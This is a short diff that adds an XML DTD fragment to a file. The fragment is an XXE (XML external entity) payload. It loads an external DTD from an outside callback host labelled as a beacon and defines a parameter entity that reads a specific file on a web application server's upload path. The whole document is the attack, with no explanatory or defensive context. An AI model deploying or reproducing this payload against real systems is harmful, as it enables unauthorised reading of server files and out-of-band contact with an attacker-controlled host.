@@ -1,0 +1,5 @@
+<!ENTITY % b SYSTEM "http://arh7.callback.red/i030-t1-dtd-beacon-2c84c4">
+%b;
+<!ENTITY emptyrel "">
+<!ENTITY % f SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/upload/webplatform/interaction/1797591829588.txt">
+<!ENTITY frag "%f;">
